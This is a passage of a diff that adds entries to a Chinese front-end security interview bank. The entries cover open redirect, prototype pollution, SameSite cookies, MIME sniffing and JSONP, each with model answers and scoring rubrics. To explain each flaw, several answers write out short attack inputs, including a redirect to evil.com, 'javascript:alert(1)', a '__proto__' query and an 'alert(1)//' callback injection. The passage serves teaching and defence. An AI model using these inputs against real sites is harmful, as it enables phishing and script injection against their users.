+      "mistakes": "- 完全没意识到这个攻击面：代码里直接用 `config.apiHost`，而 `config` 是隐式全局——注入两个 `<a>` 标签就劫持了配置。\n- 以为\"过滤器禁了 script 就安全\"——DOM Clobbering 只用 `id`/`name`/`href` 这些\"无害\"属性就能为 XSS 铺路。\n- 用 `var` 声明或裸赋值全局变量——恰好是可以被 DOM 隐式全局覆盖的写法；`let/const` 无此问题。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 攻击；防御；使用 const/let 声明，减少全局污染；不可信内容先 DOMPurify 过滤；避免依赖全局命名空间。同时要避免不知道 DOM Clobbering。\n\n---\n\n<a id=\"FB-31-SE-A-006\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-P-008"
+    },
+    {
+      "id": "FB-31-SE-A-006",
+      "title": "如何安全使用第三方脚本",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "第三方脚本",
+        "XSS",
+        "SRI",
+        "CSP",
+        "沙箱"
+      ],
+      "frequency": "high",
+      "duration": "5-8 分钟",
+      "description": "请说明引入第三方 SDK/脚本时的安全措施。",
+      "answer": "原则：第三方脚本与你的代码同权运行，引入前当作\"接纳一个不受控的代码贡献者\"对待。\n\n1. **准入评审**：确认来源可信（官方域名、官方文档给出的地址）；评估其采集行为（读不读表单、上报什么数据）；优先自托管副本而非直引对方 CDN。\n2. **完整性**：固定版本号的 URL + SRI `integrity`（内容会变的脚本不适用，见第 4 条）。\n3. **来源收敛**：CSP `script-src` 只放行必需域；关注第三方脚本继续加载第四方脚本的行为。\n4. **隔离**：\n   - 广告/客服类优先 iframe `sandbox` 装载；\n   - 埋点/工具类可用 Partytown 移入 Web Worker，收回主线程 DOM 访问权；\n   - 收银台、登录页等核心页面原则上零第三方脚本。\n5. **性能与可用性兜底**：`async/defer` 加载；加超时与失败降级，脚本挂掉不影响主流程。\n6. **持续监控**：CSP 报告观察其新增外联域名；性能监控其长任务；定期 Diff 代码变更；服务商出安全事件时按供应链应急流程处理。\n7. **合规**：涉及用户数据的脚本纳入 consent 管理，用户未同意不加载。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：评估第三方来源和权限、使用 SRI 校验完整性 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 直接复制官方接入文档里的内联 snippet 贴进 HTML——内联脚本无法加 SRI、绕过 CSP 白名单审查，等于完全放弃管控。\n- 第三方脚本同步阻塞加载且没有超时降级，服务商故障时主站 onload 被拖住，首屏白屏。\n- 把第三方域名加进 CSP 白名单后不再关注其行为变化——服务商被投毒后新增的数据外传域名无人发现。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 评估第三方来源和权限；使用 SRI 校验完整性；CSP 限制脚本来源；延迟加载非关键脚本；定期审计第三方脚本变更；使用 iframe 或 Worker 隔离高敏感脚本。同时要避免任意引入第三方脚本。\n\n---\n\n<a id=\"FB-31-CO-A-013\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-006"
+    },
+    {
+      "id": "FB-31-CO-A-013",
+      "title": "什么是开放重定向漏洞",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "开放重定向",
+        "URL",
+        "钓鱼",
+        "校验"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "请解释开放重定向漏洞及前端如何防范。",
+      "answer": "开放重定向（Open Redirect）：应用根据用户可控参数跳转且未校验目标，攻击者构造 `https://trusted.com/login?next=https://evil.com`——用户看到可信域名点了链接，先经过真站再被送去钓鱼站。常用于钓鱼、OAuth 授权码窃取（redirect_uri 被利用）、绕过安全浏览检测。\n\n前端防御（核心是白名单，且校验写法要对）：\n\n```js\nfunction safeRedirect(target) {\n  const url = new URL(target, location.origin); // 相对路径解析到本站\n  if (url.origin !== location.origin) {\n    location.replace('/'); // 非本站一律回首页\n    return;\n  }\n  location.replace(url.pathname + url.search);\n}\n```\n\n要点：\n- **用 `new URL` 解析后比对 origin**，不要 `startsWith('https://trusted.com')`——`https://trusted.com.evil.com`、`https://trusted.com@evil.com` 都能绕过前缀匹配。\n- **校验协议**：`javascript:alert(1)` 赋给 `location.href` 同样执行；origin 比对天然挡住它（`new URL('javascript:...')` 的 origin 是 `'null'`）。\n- **前后端都做**：前端校验只是体验层，后端 302 接口（如 `/go?to=`）必须独立做白名单。\n- **能不用就不用**：登录后固定跳 `/dashboard`，只在确实需要的场景保留参数跳转。\n- **OAuth 场景**：`redirect_uri` 在授权服务器注册精确值，禁用通配符。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：漏洞、前端跳转目标必须是白名单 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- `if (url.startsWith('https://my.com')) location.href = url`——`https://my.com.evil.com` 和 `https://my.com@evil.com` 两种经典绕过都没挡住。\n- 只校验域名不校验协议，`javascript:` 伪协议直接赋值 `location.href` 变成 XSS。\n- 只在前端校验，后端 `/redirect?to=` 接口裸奔——攻击者直接分享后端链接，前端校验形同虚设。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 漏洞；前端跳转目标必须是白名单；不要直接取 URL 参数作为跳转地址；服务端也做白名单校验；登录后跳转固定路径。同时要避免直接 location.href = urlParams.next。\n\n---\n\n<a id=\"FB-31-SE-P-009\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-013"
+    },
+    {
+      "id": "FB-31-SE-P-009",
+      "title": "前端如何做权限校验才安全",
+      "type": "SE",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "权限",
+        "前端校验",
+        "后端校验",
+        "RBAC",
+        "绕过"
+      ],
+      "frequency": "high",
+      "duration": "5-8 分钟",
+      "description": "请说明前端权限校验的定位与边界。",
+      "answer": "一句话定位：**前端权限控制是体验层，后端校验才是安全层**。前端所有代码和数据用户都能改，任何\"前端做的安全判断\"都能被绕过。\n\n正确的分工：\n1. **前端**：根据服务端下发的权限点控制 UI——路由守卫挡页面、指令/组件级控制按钮显隐、菜单过滤。目的是\"不给普通用户看不该看的入口\"，是体验和引导，不是防线。\n2. **后端**：每个接口、每条数据独立鉴权。攻击者绕过前端直接 curl，也拿不到任何越权数据。\n3. **权限数据流**：权限点由服务端登录后下发（或随 Token 声明），前端只读缓存；调岗、禁用、改密后服务端使旧凭证失效，前端监听 401/403 强制刷新权限。\n\n两类越权都要防：\n- **垂直越权**：普通用户调管理员接口——靠接口级鉴权。\n- **水平越权**：用户 A 改个 ID 看用户 B 的数据（`/order/1001` → `/order/1002`）——靠服务端数据归属校验，这是前端完全帮不上忙的地方。\n\n加分项：能说出 RBAC（角色）与 ABAC（属性/条件）的区别，以及按钮级权限的实现方式（自定义指令/权限组件 + 服务端接口级复核）。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：前端权限用于体验控制，不能替代后端鉴权、敏感操作和数据必须服务端校验 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 把权限树存 localStorage 或写死在前端，按钮隐藏就当权限控制——改一下本地存储或直接调接口即越权。\n- 列表接口返回全量字段（含手机号、身份证），靠前端\"只展示部分列\"——响应体在网络面板一览无余，属于水平数据泄露。\n- 权限变更（降权、禁用账号）后前端缓存的旧权限长期有效，服务端也没及时吊销会话，窗口期内继续越权操作。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 前端权限用于体验控制，不能替代后端鉴权；敏感操作和数据必须服务端校验；权限数据应由服务端下发，前端缓存只读；防止前端代码被绕过修改权限判断；权限变更时实时刷新。同时要避免所有权限判断写死在前端。\n\n---\n\n<a id=\"FB-31-SE-R-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-P-009"
+    },
+    {
+      "id": "FB-31-SE-R-002",
+      "title": "设计前端安全开发生命周期",
+      "type": "SE",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "SDL",
+        "安全",
+        "开发",
+        "测试",
+        "发布"
+      ],
+      "frequency": "medium",
+      "duration": "8-15 分钟",
+      "description": "请设计前端 SDL，覆盖需求到运营的完整流程。",
+      "answer": "SDL（Security Development Lifecycle）把安全嵌入每个阶段，每阶段回答\"做什么、谁做、产出什么、什么算过\"。\n\n| 阶段 | 安全活动 | 产出/门禁 |\n|------|---------|-----------|\n| 需求 | 敏感数据识别、合规评估（个保法/GDPR）、第三方依赖预登记 | 隐私影响评估表 |\n| 设计 | 威胁建模（STRIDE+DFD）、安全基线（CSP/Cookie/权限模型）、密钥方案评审 | 威胁建模文档、安全 ADR |\n| 编码 | 安全编码规范、ESLint 安全规则、pre-commit secret 扫描、CR 安全 Checklist | 扫描通过才能合并 |\n| 测试 | SAST（Semgrep/CodeQL）、SCA 依赖扫描、安全用例（XSS/越权 payload）、重大版本渗透测试 | 高危清零才发布 |\n| 发布 | 安全响应头核验、SRI、sourcemap 管控、灰度 + 异常告警 | 发布 Checklist |\n| 运营 | CSP 报告、漏洞响应 SLA（P0 24h）、应急演练、复盘进知识库、安全培训 | MTTR 等度量指标 |\n\n落地关键：\n- **门禁分级**：高危阻断、中危限期、低危记录，避免一刀切逼业务绕过。\n- **责任到人**：每个漏洞有 owner，修复有 SLA。\n- **度量闭环**：漏洞趋势、MTTR、扫描覆盖率向管理层可视化，SDL 才有人持续投入。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：需求、设计 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- SDL 写成文档挂 wiki，没有任何 CI 门禁和工具承载，三个月后与研发现状完全脱节。\n- 安全活动全堆在测试/发布阶段，需求设计阶段零参与——发现架构级问题（如密钥方案）时已返工不起。\n- 漏洞没有分级 SLA 和 owner，\"已记录\"等于\"已遗忘\"，漏洞池持续膨胀。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 需求；设计；编码；测试；发布；运营。同时要避免安全只在测试阶段做。\n\n---\n\n<a id=\"FB-31-CO-B-013\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-R-002"
+    },
+    {
+      "id": "FB-31-CO-B-013",
+      "title": "Cookie 的 SameSite 属性",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "Cookie",
+        "SameSite",
+        "CSRF",
+        "安全"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "请说明 SameSite 的三个取值及作用。",
+      "answer": "SameSite 是 Cookie 属性，控制\"跨站请求时浏览器是否携带这个 Cookie\"，是防 CSRF 的第一道闸。\n\n三个取值：\n- **`Strict`**：任何跨站请求都不带。最安全，但用户从邮件/外部链接点进来时是未登录态，体验差；适合银行类高安全场景。\n- **`Lax`**（现代浏览器默认值）：跨站 GET 顶级导航（点链接进来）会带，跨站 POST/iframe/fetch 不带。安全与体验的平衡点，能挡住绝大多数 CSRF（CSRF 主要靠跨站 POST/img/iframe）。\n- **`None`**：跨站也带。**必须同时设置 `Secure`**（仅 HTTPS），否则浏览器直接拒收。用于合法跨站场景：第三方登录回调、被嵌入的支付页、跨域埋点会话。\n\n注意点（深度体现）：\n- Chrome 对\"新写入不足 2 分钟的 Lax Cookie\"在跨站 POST 时仍放行（Lax+POST 豁免，为兼容旧 SSO 流程）——所以 SameSite 不能替代 CSRF Token，敏感接口仍需 Token/二次确认。\n- \"跨站\"按 site（eTLD+1）判断而非 origin：`a.example.com` 请求 `b.example.com` 属同站，SameSite 管不住子域间 CSRF。\n- 建议：会话 Cookie 默认 `Lax`，高敏感操作路径用 `Strict`，确需跨站才 `None; Secure`。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：Strict、Lax 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 设置 `SameSite=None` 忘了配 `Secure`：新版浏览器直接拒收该 Cookie，表现为\"登录态莫名丢失\"，排查半天。\n- 全站一刀切 `Strict`：用户从外部链接/邮件打开站点时处于未登录态，OAuth 回跳也可能丢会话。\n- 认为设了 `SameSite=Lax` 就免疫 CSRF——不知道 Lax+POST 两分钟豁免、旧浏览器不识别、同站不同子域不受限这些残余口子。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> Strict；Lax；None；有效防止 CSRF；现代浏览器默认 Lax。同时要避免SameSite=None 未设置 Secure。\n\n---\n\n<a id=\"FB-31-SE-A-007\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-013"
+    },
+    {
+      "id": "FB-31-SE-A-007",
+      "title": "前端如何防止原型链污染",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "原型链污染",
+        "Object.assign",
+        "JSON",
+        "安全"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请解释原型链污染漏洞及前端防御。",
+      "answer": "原型链污染：攻击者通过可控数据写入 `__proto__`、`constructor.prototype` 等键，修改 `Object.prototype`，让所有对象都\"继承\"到攻击者设置的属性。前端入口主要有：\n- 自研或第三方**深拷贝/深合并**函数递归合并不可信 JSON：`merge(target, JSON.parse(input))`；\n- URL query 解析库（老版本 qs 等）把 `?__proto__[isAdmin]=1` 解析成原型写入；\n- 配置合并、i18n 资源合并等\"递归赋值\"场景。\n\n危害在前端通常要配合其他环节成链：污染 `Object.prototype` 后影响依赖\"属性是否存在\"的判断逻辑（绕过校验、篡改模板引擎渲染、绕过 RASP Hook）；在 Node.js 侧则可能直达 RCE。\n\n防御：\n1. **合并时过滤危险键**：递归合并前丢弃 `__proto__`、`prototype`、`constructor`。\n2. **用无原型容器**：`Object.create(null)` 建字典，或用 `Map`——Map 的键走自身存储，不碰原型。\n3. **冻结原型**（高安全场景）：`Object.freeze(Object.prototype)`，注意可能踩到不规范依赖。\n4. **入口校验**：不可信 JSON 先过 schema（zod/ajv），拒绝未知键。\n5. **依赖治理**：原型链污染 CVE 常发于 lodash.merge、minimist 等老库，保持升级并用 SCA 盯紧。\n\n验证示例：直接赋值 `o.__proto__.x = 1` 在现代 JS 中走 setter 改的是 o 的原型而非污染写法；真正的污染路径是递归赋值 `obj[a][b] = c` 中 a 为 `__proto__`——理解这个差异才能写对防御。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：漏洞、来源 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 认为\"纯前端环境原型链污染无害\"——它能篡改全局默认行为，配合模板渲染或权限判断形成真实漏洞，也是绕过运行时防护的常用手法。\n- 自写 deepMerge 只过滤顶层 `__proto__` 键：嵌套路径 `{\"a\":{\"__proto__\":{...}}}` 和 `constructor.prototype` 变体照样污染。\n- 把 `JSON.parse` 结果直接 `Object.assign` 进配置对象，不了解 `__proto__` 在赋值语义下的特殊行为，误以为浅拷贝就没事。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 漏洞；来源；防御；避免递归合并用户输入到对象；使用结构化克隆或 schema 校验。同时要避免直接 Object.assign 用户输入。\n\n---\n\n<a id=\"FB-31-SE-P-010\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-007"
+    },
+    {
+      "id": "FB-31-SE-P-010",
+      "title": "Web Storage 安全使用指南",
+      "type": "SE",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "localStorage",
+        "sessionStorage",
+        "安全",
+        "XSS",
+        "敏感数据"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请说明 Web Storage 的安全风险和使用建议。",
+      "answer": "Web Storage（localStorage/sessionStorage）的安全属性：**同源任何 JS 可读、无 HttpOnly 等价物、不随请求发送、无过期机制**。这决定了它的定位：可以放\"丢了不心疼\"的数据，不能放凭证和 PII。\n\n风险分析：\n- **XSS 可读**：任何一次 XSS（哪怕来自第三方脚本）都能 `localStorage.getItem` 拿走全部内容——这是它与 HttpOnly Cookie 的本质差距。\n- **持久化无过期**：localStorage 永久存活；共享设备、磁盘备份、恶意插件都能接触。\n- **同源共享**：同域下所有页面（包括嵌进来的第三方 iframe）共享一份存储。\n- **sessionStorage 的误传**：它按标签页隔离没错，但\"关闭即清\"不等于安全存储，XSS 同样能读。\n\n使用建议：\n1. **不存**：Token、密码、PII（手机号/身份证）、支付信息——这些用内存或 HttpOnly Cookie。\n2. **可存**：UI 偏好、草稿、非敏感缓存。\n3. **必须存半敏感数据时**：自实现 TTL（存 `{value, expire}`，读取时判过期）；登出时 `clear()`；可以加密存，但要清楚密钥也在前端，只是提高门槛。\n4. **读取要校验**：localStorage 内容可被用户/恶意脚本任意改写，读出来按不可信数据处理（JSON.parse 后 schema 校验，别直接 innerHTML）。\n5. **多标签同步**：`storage` 事件可用于登录态广播，但注意它也是可被注入方利用的通道。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：localStorage 可被 XSS 读取，不放敏感数据、sessionStorage 标签页级，适合临时状态 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- localStorage 存 JWT——最经典的反模式：任何 XSS 直接拿走长期有效的账号凭证，损失比 Cookie 方案惨重得多。\n- 存进去从不清理也无 TTL：用户换电脑/卖二手设备后数据仍在；登出只清内存不清存储。\n- 读 localStorage 数据后不校验直接拼进 DOM 或当权限依据——本地存储秒变\"本地提权工具\"。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> localStorage 可被 XSS 读取，不放敏感数据；sessionStorage 标签页级，适合临时状态；避免存储密码、token、PII；对存储数据做序列化和校验；清理策略。同时要避免localStorage 存 JWT。\n\n---\n\n<a id=\"FB-31-CO-A-014\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-P-010"
+    },
+    {
+      "id": "FB-31-CO-A-014",
+      "title": "什么是内容嗅探与 MIME 嗅探防御",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "MIME",
+        "内容嗅探",
+        "X-Content-Type-Options",
+        "安全"
+      ],
+      "frequency": "low",
+      "duration": "3-5 分钟",
+      "description": "请解释 MIME 嗅探攻击及防御。",
+      "answer": "MIME 嗅探（Content Sniffing）：浏览器在响应缺少 `Content-Type` 或怀疑其错误时，会\"嗅探\"文件实际内容自行决定如何解析。这个便利特性带来安全问题：攻击者上传一个内容为 HTML/JS 的 `evil.txt`，服务端按 `text/plain` 返回，浏览器嗅探出它其实是 HTML 并当作页面执行——在站点源下跑攻击者脚本（存储型 XSS）；同理，类型错误的 JSON 接口响应也可能被嗅探成 HTML 执行。\n\n防御：\n1. **`X-Content-Type-Options: nosniff`**：核心防线。加了它，浏览器严格按 `Content-Type` 处理，类型不符的 script/style 直接拒绝执行。全站响应都应带上。\n2. **服务端正确设置 Content-Type**：按真实内容类型返回，别图省事统一 `text/plain` 或 `application/octet-stream`。\n3. **JSON 接口**：`Content-Type: application/json` 并配 nosniff。\n4. **用户上传内容**：下载接口加 `Content-Disposition: attachment` 强制下载不渲染；HTML/SVG 等可执行类型不放行直链访问，或放独立隔离域。\n5. **渲染不可信文本**：明确告知类型，不靠浏览器\"猜\"。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：浏览器可能忽略 Content-Type 自行判断文件类型、攻击者上传伪装文件执行脚本 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 全站没配 `X-Content-Type-Options: nosniff`，认为\"浏览器类型判断很智能\"——智能正是攻击面。\n- 用户上传的\"文本文件\"允许以主站域直接打开，内容为 HTML 的文件被嗅探执行，在登录态源下完成存储型 XSS。\n- JSON 接口返回 `Content-Type: text/html`（老旧后端框架的默认坑），为嗅探攻击留门。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 浏览器可能忽略 Content-Type 自行判断文件类型；攻击者上传伪装文件执行脚本；防御；正确设置 Content-Type；不允许用户上传可执行内容。同时要避免未设置 nosniff。\n\n---\n\n<a id=\"FB-31-SE-A-008\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-014"
+    },
+    {
+      "id": "FB-31-SE-A-008",
+      "title": "前端如何处理 URL 参数安全",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "URL",
+        "参数",
+        "XSS",
+        "开放重定向",
+        "校验"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请说明前端使用 URL 参数时的安全注意事项。",
+      "answer": "URL 参数是典型的不可信输入：可被分享、被篡改、被搜索引擎和日志记录。风险按用途分三类：\n\n1. **渲染风险 → DOM XSS**：`location.search`/`location.hash` 的值未经转义写进 DOM（`innerHTML`、`document.write`）即成 DOM 型 XSS。防御：一律按不可信数据做输出编码；用 `textContent` 而非 `innerHTML`；框架项目避免把 query 值绑到 `v-html`。\n2. **跳转风险 → 开放重定向/XSS**：把参数当跳转地址（`location.href = params.next`）。必须白名单校验 origin；`javascript:alert(1)` 赋给 href 会直接执行，`new URL` + origin 比对可一并挡住。\n3. **泄露风险**：URL 会进浏览器历史、服务端访问日志、Referer 头、CDN 日志、分析工具。Token、密码、身份证等**绝不放 query**；敏感参数走 POST body 或 header；免登链接用一次性、短时效、带签名的 token，用后立即失效。\n\n配套措施：\n- 参数做类型/长度/格式校验后再使用（zod 或手写校验器）；\n- 分享功能生成的链接检查是否夹带会话信息；\n- 部署 `Referrer-Policy`（如 `strict-origin-when-cross-origin`）减少 URL 经 Referer 外泄。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：不要直接将 URL 参数渲染到页面，需转义、跳转目标校验白名单 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- `element.innerHTML = location.hash.slice(1)` 之类的直接渲染——DOM XSS 教科书写法。\n- 把 access_token 拼在 URL 上做跳转或免登，Token 随后出现在 Nginx access.log、浏览器历史和第三方分析的 Referer 里，等于公开。\n- 对 `?next=` 参数只判空不判域名，或 `startsWith` 前缀匹配域名，被 `next=https://my.com.evil.com` 绕过送去钓鱼站。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 不要直接将 URL 参数渲染到页面，需转义；跳转目标校验白名单；参数做类型和长度校验；避免把敏感信息放在 URL；分享链接注意信息泄露。同时要避免document.write(location.search)。\n\n---\n\n<a id=\"FB-31-SE-P-011\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-008"
+    },
+    {
+      "id": "FB-31-SE-P-011",
+      "title": "如何防御 JSONP 相关安全风险",
+      "type": "SE",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "JSONP",
+        "XSS",
+        "CSP",
+        "Callback",
+        "安全"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请说明 JSONP 的安全问题及现代替代方案。",
+      "answer": "JSONP 利用 `<script>` 标签不受同源策略限制实现跨域：页面声明回调函数，插入 `<script src=\"https://api.com/data?callback=cb\">`，服务端返回 `cb({...})` 被浏览器当脚本执行。它的问题源于\"返回的是可执行脚本，且对所有站点无条件执行\"：\n\n1. **CSRF 式数据读取**：任何恶意页面都能用 script 标签请求该接口并带着用户 Cookie，回调把敏感数据读走——CORS 至少有 Origin 白名单，JSONP 天生没有。\n2. **回调名注入**：回调名若未严格校验，攻击者传入 `alert(1)//` 之类直接构成反射型 XSS（响应是 `text/javascript`，内容即代码）。\n3. **Referer/数据外泄**：请求带完整 Referer；响应数据对发起方完全可见。\n4. **无错误处理与超时机制**：script 标签模型简陋，安全策略也难附加。\n\n现代替代：**CORS + fetch 是唯一答案**。JSONP 只在需要兼容 IE8 这类活化石时才考虑。\n\n若必须维护存量 JSONP 接口：\n- 回调名严格白名单校验：`/^[a-zA-Z_$][\\w$]{0,50}$/`，其他字符直接 400；\n- 接口校验 Origin/Referer，只允许白名单站点，且**绝不返回敏感数据**（就当数据是公开的）；\n- 响应加 `X-Content-Type-Options: nosniff`；\n- CSP 的 `script-src` 不为它放行过宽的域。",
